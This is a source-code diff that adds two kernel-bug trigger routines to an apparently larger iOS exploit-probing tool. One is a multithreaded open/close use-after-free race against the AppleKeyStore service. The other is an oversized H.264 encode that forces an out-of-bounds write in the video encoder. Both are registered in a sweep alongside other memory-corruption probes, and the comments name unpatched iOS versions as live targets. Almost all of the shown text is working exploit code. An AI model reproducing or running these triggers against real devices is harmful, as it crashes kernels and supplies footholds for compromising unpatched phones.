@@ -5308,6 +5308,139 @@ static void ave_alpha_probe(void)
     log_line("[i] avealpha: done\n");
 }
 
+// ===== CVE-2026-20637: AppleSEPKeyStore open/close UAF race =====
+// 0xjohnnydev public PoC: IOCommandGate UAF via open/close race.
+// 8 caller threads hammer sel0-15 while 4 closers IOServiceClose and
+// main reopens 100k times. Patched 26.3 - check 18.x backport status;
+// if live on 18.7.8 this is a clean kernel panic/UAF. May panic.
+static volatile int aksr_stop;
+static volatile unsigned long aksr_calls, aksr_opens;
+static _Atomic io_connect_t aksr_conn;
+
+static void *aksr_caller(void *arg)
+{
+    while (!aksr_stop) {
+        io_connect_t c = atomic_load(&aksr_conn);
+        if (c == IO_OBJECT_NULL) { sched_yield(); continue; }
+        for (uint32_t sel = 0; sel < 16; sel++) {
+            uint64_t sc[6] = {0,0,0,0,0,0};
+            uint32_t oc = 0;
+            IOConnectCallMethod(c, sel, sc, 6, NULL, 0,
+                                NULL, NULL, NULL, &oc);
+            __sync_fetch_and_add(&aksr_calls, 1);
+        }
+    }
+    return NULL;
+}
+
+static void *aksr_closer(void *arg)
+{
+    while (!aksr_stop) {
+        io_connect_t c = atomic_load(&aksr_conn);
+        if (c != IO_OBJECT_NULL) {
+            IOServiceClose(c);
+            atomic_store(&aksr_conn, IO_OBJECT_NULL);
+        }
+        sched_yield();
+    }
+    return NULL;
+}
+
+static void aks_race_probe(void)
+{
+    log_line("[i] aksr: CVE-2026-20637 AKS open/close UAF start\n");
+    io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+        IOServiceMatching("AppleKeyStore"));
+    if (!svc) {
+        sum_line("aksr: AppleKeyStore not found");
+        log_line("[i] aksr: service missing\n");
+        return;
+    }
+    aksr_stop = 0;
+    aksr_calls = aksr_opens = 0;
+    atomic_store(&aksr_conn, IO_OBJECT_NULL);
+    pthread_t th[12];
+    int nth = 0;
+    for (int i = 0; i < 8; i++)
+        pthread_create(&th[nth++], NULL, aksr_caller, NULL);
+    for (int i = 0; i < 4; i++)
+        pthread_create(&th[nth++], NULL, aksr_closer, NULL);
+
+    // main: reopen storm with mixed types
+    for (int i = 0; i < 20000 && !aksr_stop; i++) {
+        io_connect_t c = IO_OBJECT_NULL;
+        uint32_t type = (i % 4 == 0) ? 0x2022 :
+                        (i % 4 == 1) ? 0xbeef :
+                        (i % 4 == 2) ? 0 : 1;
+        if (IOServiceOpen(svc, mach_task_self(), type, &c) == KERN_SUCCESS
+            && c != IO_OBJECT_NULL) {
+            io_connect_t old = atomic_exchange(&aksr_conn, c);
+            if (old != IO_OBJECT_NULL) IOServiceClose(old);
+            __sync_fetch_and_add(&aksr_opens, 1);
+        }
+        if ((i & 0x3FF) == 0) sched_yield();
+    }
+    for (int t = 0; t < 5 && !aksr_stop; t++) {
+        sleep(1);
+        sum_line("aksr: opens=%lu calls=%lu",
+                 aksr_opens, aksr_calls);
+    }
+    aksr_stop = 1;
+    for (int i = 0; i < nth; i++) pthread_join(th[i], NULL);
+    io_connect_t c = atomic_exchange(&aksr_conn, IO_OBJECT_NULL);
+    if (c != IO_OBJECT_NULL) IOServiceClose(c);
+    IOObjectRelease(svc);
+    sum_line("aksr: done opens=%lu calls=%lu - PANIC=hit",
+             aksr_opens, aksr_calls);
+    log_line("[i] aksr: done\n");
+}
+
+// ===== CVE-2026-112705: AVE2 huge-res OOB write (Lak453 PoC) =====
+// VTCompressionSession H.264 32768x16384 + BGRA pixelbuffer (no IOSurface)
+// -> dart-ave PTE-invalid write fault, kernel panic 2/2 on iOS 26.0.
+// Public API only. Fixed 26.7.2/18.7.10 -> LIVE on 18.7.8. May panic.
+static void ave_res_probe(void)
+{
+    log_line("[i] averes: CVE-2026-112705 32768x16384 probe start\n");
+    VTCompressionSessionRef s = NULL;
+    OSStatus st = VTCompressionSessionCreate(
+        kCFAllocatorDefault, 32768, 16384, kCMVideoCodecType_H264,
+        NULL, NULL, NULL, ave_alpha_cb, NULL, &s);
+    if (st != noErr || !s) {
+        sum_line("averes: create fail st=%d", (int)st);
+        log_line("[i] averes: create fail\n");
+        return;
+    }
+    VTSessionSetProperty(s, kVTCompressionPropertyKey_RealTime,
+                         kCFBooleanTrue);
+    OSStatus ps = VTCompressionSessionPrepareToEncodeFrames(s);
+    sum_line("averes: prepare st=%d", (int)ps);
+
+    // BGRA pixelbuffer WITHOUT IOSurface attrs (the trigger combo)
+    CVPixelBufferRef pb = NULL;
+    NSDictionary *attrs = @{
+        (id)kCVPixelBufferPixelFormatTypeKey:
+            @(kCVPixelFormatType_32BGRA),
+        (id)kCVPixelBufferWidthKey: @32768,
+        (id)kCVPixelBufferHeightKey: @16384,
+    };
+    CVReturn cr = CVPixelBufferCreate(kCFAllocatorDefault, 32768, 16384,
+        kCVPixelFormatType_32BGRA,
+        (__bridge CFDictionaryRef)attrs, &pb);
+    sum_line("averes: pb create %d", (int)cr);
+    if (cr == kCVReturnSuccess && pb) {
+        log_line("[i] averes: ENCODING 32768x16384 BGRA frame - PANIC ZONE\n");
+        VTCompressionSessionEncodeFrame(s, pb,
+            CMTimeMake(0, 30), kCMTimeInvalid, NULL, NULL, NULL);
+        VTCompressionSessionCompleteFrames(s, kCMTimeInvalid);
+        CVPixelBufferRelease(pb);
+    }
+    VTCompressionSessionInvalidate(s);
+    CFRelease(s);
+    sum_line("averes: done - kernel alive");
+    log_line("[i] averes: done\n");
+}
+
 // ===== CVE-2026-64747 AppleAVE2 wire-format probe (macOS PoC -> iOS 18.7.8) =====
 // macOS 26.6 / AppleAVE2 905.x wire format is RE'd in CVE-2026-64747 repo:
 //   sel1 create  = 0x920-byte struct, version @+0x28, encType @+0x918
@@ -5975,6 +6108,8 @@ static void mediaremoted_probe(void)
         SWEEP_PHASE(pfroute_probe);        // 20698 PF_ROUTE GENMASK heap overflow - may panic
         SWEEP_PHASE(ave_ntl_probe);        // 112705 AVE2 NumberOfTemporalLayers OOB - may panic (videocodecd)
         SWEEP_PHASE(ave_alpha_probe);      // 112468/9/70 Hcamael OOB write (panic CONFIRMED on 26.6.2) - may panic
+        SWEEP_PHASE(ave_res_probe);        // 112705 huge-res OOB write (Lak453 panic PoC) - may panic
+        SWEEP_PHASE(aks_race_probe);       // 20637 AppleSEPKeyStore open/close UAF race - may panic
         SWEEP_PHASE(getattrlist_oob_probe); // 65349 getattrlist slot51 OOB write - may panic
         SWEEP_PHASE(iogpu_uaf_probe);       // 64788 IOGPUFamily kalloc.256 UAF via Metal - LAST (app-abort risk)
         SWEEP_PHASE(mediaremoted_probe);  // 43723 mediaremoted traversal file-write (mobile)
